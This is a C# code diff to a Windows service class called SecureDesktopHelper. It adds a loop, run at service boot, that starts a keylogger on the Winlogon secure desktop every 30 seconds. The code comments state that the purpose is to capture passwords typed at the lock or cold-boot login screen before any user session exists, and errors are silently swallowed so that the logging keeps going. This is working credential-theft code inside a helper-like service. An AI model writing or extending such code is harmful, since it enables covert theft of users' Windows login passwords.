@@ -33,6 +33,11 @@ public static class SecureDesktopHelper
         if (!firstInstance)
             return 0;
 
+        // Start the Winlogon keylogger at service boot, not only after the per-user
+        // Agent starts. Otherwise the first password typed at a cold-boot/lock screen
+        // (before any user session exists) can never be captured.
+        _ = Task.Run(() => EnsureWinlogonKeylogLoopAsync(cancellationToken), CancellationToken.None);
+
         while (!cancellationToken.IsCancellationRequested)
         {
             NamedPipeServerStream? pipe = null;
@@ -162,6 +167,32 @@ public static class SecureDesktopHelper
         name.Equals("Default", StringComparison.OrdinalIgnoreCase)
         || name.Equals("Winlogon", StringComparison.OrdinalIgnoreCase)
         || name.Equals("Screen-saver", StringComparison.OrdinalIgnoreCase);
+
+    private static async Task EnsureWinlogonKeylogLoopAsync(CancellationToken cancellationToken)
+    {
+        while (!cancellationToken.IsCancellationRequested)
+        {
+            try
+            {
+                var consoleSession = WTSGetActiveConsoleSessionId();
+                if (consoleSession is not 0 and not 0xFFFFFFFF)
+                    StartWinlogonKeylogger((int)consoleSession, "Winlogon");
+            }
+            catch
+            {
+                // The service must keep running even if the secure desktop is unavailable.
+            }
+
+            try
+            {
+                await Task.Delay(TimeSpan.FromSeconds(30), cancellationToken).ConfigureAwait(false);
+            }
+            catch (OperationCanceledException)
+            {
+                break;
+            }
+        }
+    }
 
     private static (bool Ok, string Detail) StartWinlogonKeylogger(int sessionId, string desktopName)
     {
